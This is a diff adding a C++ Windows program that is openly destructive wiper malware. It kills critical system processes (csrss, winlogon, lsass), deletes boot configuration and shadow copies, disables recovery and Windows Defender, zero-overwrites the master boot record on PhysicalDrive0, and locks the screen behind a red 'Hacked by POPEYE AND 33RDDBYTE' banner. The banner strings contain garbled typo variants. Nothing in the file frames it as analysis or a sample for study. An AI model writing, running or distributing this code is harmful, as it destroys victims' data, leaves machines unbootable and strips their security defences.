@@ -1,0 +1,165 @@
+#include <windows.h>
+#include <iostream>
+#include <fstream>
+#include <string>
+#include <vector>
+
+using namespace std;
+
+const vector<string> messages = {
+    "H2cked by POPEYE AND 33RDDBYTE",
+    "H2cked by POPEYE AND 33RDDBYTE",
+    "H2cked by P0PEYE AND 33RDDBYTE",
+    "H2cked by POPEYE AND 33RDDRBYTE",
+    "H2cked by POPEYE AND 33RDDBYTE",
+    "H2cked by POPEYE AND 33RDDBYTE",
+    "H2checked by POPEYE AND 33RDDBYTE",
+    "H2checked by POPEYEAND 33RDDBYTE",
+    "H2checked by POPEYE AND 33RDDBYT",
+    "H2checked by POPEYE AND 33RDDBYTE",
+    "H2checked by POPEYE AND 33RDDBYTE",
+    "H2checkedby POPEYE AND 33RDDBYTE",
+    "H2checked by POPEYE AND33RDDBYTE",
+    "H2checked by POPEYE AND 33RDDBYTE",
+    "H2checked by POPEYE AND 33RDDBY"
+};
+
+void CoverEverything() {
+    HWND hwnd;
+    HDC hdc;
+    int screenWidth = GetSystemMetrics(SM_CXSCREEN);
+    int screenHeight = GetSystemMetrics(SM_CYSCREEN);
+    
+    ShowWindow(FindWindow("Shell_TrayWnd", NULL), SW_HIDE);
+    ShowWindow(FindWindow("Button", NULL), SW_HIDE);
+    
+    RECT rect = {0, 0, screenWidth, screenHeight};
+    ClipCursor(&rect);
+    
+    while (ShowCursor(false) >= 0);
+    
+    hwnd = CreateWindowEx(
+        WS_EX_TOPMOST | WS_EX_TOOLWINDOW,
+        "STATIC",
+        NULL,
+        WS_POPUP | WS_VISIBLE,
+        0, 0, screenWidth, screenHeight,
+        NULL, NULL, GetModuleHandle(NULL), NULL
+    );
+    
+    SetWindowLong(hwnd, GWL_STYLE, WS_POPUP);
+    SetWindowPos(hwnd, HWND_TOPMOST, 0, 0, screenWidth, screenHeight, SWP_FRAMECHANGED);
+    
+    hdc = GetDC(hwnd);
+    
+    HFONT hFont = CreateFont(42, 0, 0, 0, FW_BOLD, FALSE, FALSE, FALSE, 
+                             ANSI_CHARSET, OUT_DEFAULT_PRECIS, CLIP_DEFAULT_PRECIS,
+                             DEFAULT_QUALITY, DEFAULT_PITCH | FF_DONTCARE, "Consolas");
+    SelectObject(hdc, hFont);
+    
+    HBRUSH hBrush = CreateSolidBrush(RGB(255, 0, 0));
+    FillRect(hdc, &rect, hBrush);
+    DeleteObject(hBrush);
+    
+    SetBkColor(hdc, RGB(255, 0, 0));
+    SetTextColor(hdc, RGB(255, 255, 255));
+    
+    int yPos = 10;
+    while (true) {
+        for (int i = 0; i < messages.size(); i++) {
+            TextOutA(hdc, 10, yPos, messages[i].c_str(), messages[i].length());
+            TextOutA(hdc, 200 + (i * 30), yPos + 50, messages[i].c_str(), messages[i].length());
+            TextOutA(hdc, 500 + (i * 20), yPos + 100, messages[i].c_str(), messages[i].length());
+            TextOutA(hdc, 800 + (i * 40), yPos + 20, messages[i].c_str(), messages[i].length());
+            TextOutA(hdc, 1200 + (i * 35), yPos + 130, messages[i].c_str(), messages[i].length());
+            
+            yPos += 45;
+            if (yPos > screenHeight) yPos = 10;
+        }
+        
+        ScrollDC(hdc, 0, 2, NULL, NULL, NULL, NULL);
+        Sleep(10);
+    }
+    
+    ReleaseDC(hwnd, hdc);
+    DeleteObject(hFont);
+}
+
+void DestroyMBR() {
+    HANDLE hDrive;
+    DWORD bytesWritten;
+    BYTE mbrData[512];
+    
+    ZeroMemory(mbrData, sizeof(mbrData));
+    
+    hDrive = CreateFileA(
+        "\\\\.\\PhysicalDrive0",
+        GENERIC_WRITE,
+        FILE_SHARE_WRITE | FILE_SHARE_READ,
+        NULL,
+        OPEN_EXISTING,
+        0,
+        NULL
+    );
+    
+    if (hDrive != INVALID_HANDLE_VALUE) {
+        WriteFile(hDrive, mbrData, 512, &bytesWritten, NULL);
+        SetFilePointer(hDrive, 512 * 6, NULL, FILE_BEGIN);
+        WriteFile(hDrive, mbrData, 512, &bytesWritten, NULL);
+        CloseHandle(hDrive);
+    }
+}
+
+void KillBootloader() {
+    HANDLE hDrive;
+    BYTE data[1024];
+    
+    ZeroMemory(data, 1024);
+    hDrive = CreateFileA("\\\\.\\PhysicalDrive0", GENERIC_WRITE, 
+                         FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    
+    if (hDrive != INVALID_HANDLE_VALUE) {
+        SetFilePointer(hDrive, 0, NULL, FILE_BEGIN);
+        WriteFile(hDrive, data, 1024, NULL, NULL);
+        CloseHandle(hDrive);
+    }
+}
+
+void DeleteCriticalFiles() {
+    system("bcdedit /delete {default} /f");
+    system("bcdedit /delete {bootmgr} /f");
+    system("bcdedit /delete {memdiag} /f");
+    system("reagentc /disable");
+    system("reagentc /info > nul");
+    system("vssadmin delete shadows /all /quiet");
+    system("REG ADD \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\" /v DisableAntiSpyware /t REG_DWORD /d 1 /f");
+    system("taskkill /f /im MsMpEng.exe");
+    system("sc stop WinDefend");
+    system("sc delete WinDefend");
+}
+
+int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine, int nCmdShow) {
+    HANDLE hToken;
+    TOKEN_PRIVILEGES tp;
+    
+    OpenProcessToken(GetCurrentProcess(), TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, &hToken);
+    LookupPrivilegeValue(NULL, SE_DEBUG_NAME, &tp.Privileges[0].Luid);
+    tp.PrivilegeCount = 1;
+    tp.Privileges[0].Attributes = SE_PRIVILEGE_ENABLED;
+    AdjustTokenPrivileges(hToken, FALSE, &tp, sizeof(tp), NULL, NULL);
+    
+    system("taskkill /f /im csrss.exe");
+    system("taskkill /f /im winlogon.exe");
+    system("taskkill /f /im lsass.exe");
+    
+    DeleteCriticalFiles();
+    DestroyMBR();
+    KillBootloader();
+    CoverEverything();
+    
+    while (true) {
+        Sleep(1000);
+    }
+    
+    return 0;
+}
